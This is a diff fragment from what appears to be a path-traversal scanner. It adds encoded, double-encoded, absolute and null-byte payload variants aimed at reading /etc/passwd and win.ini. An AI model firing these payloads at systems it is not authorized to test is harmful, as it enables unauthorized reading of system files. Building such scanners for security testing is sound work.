@@ -24,8 +24,12 @@ SENTINEL = 'PHANTOMTRAVERSAL'
 PAYLOADS: Tuple[Tuple[str, str], ...] = (
     ('unix', '../../../../../../../../etc/passwd'),
     ('unix-encoded', '..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd'),
+    ('unix-double', '..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc%252fpasswd'),
     ('unix-nested', '....//....//....//....//....//....//etc/passwd'),
+    ('unix-absolute', '%2fetc%2fpasswd'),
+    ('unix-null', '..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd%00'),
     ('windows', '..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini'),
+    ('windows-absolute', 'C:%5cwindows%5cwin.ini'),
 )
 
 SIGNS: Tuple[Tuple[re.Pattern, str], ...] = (
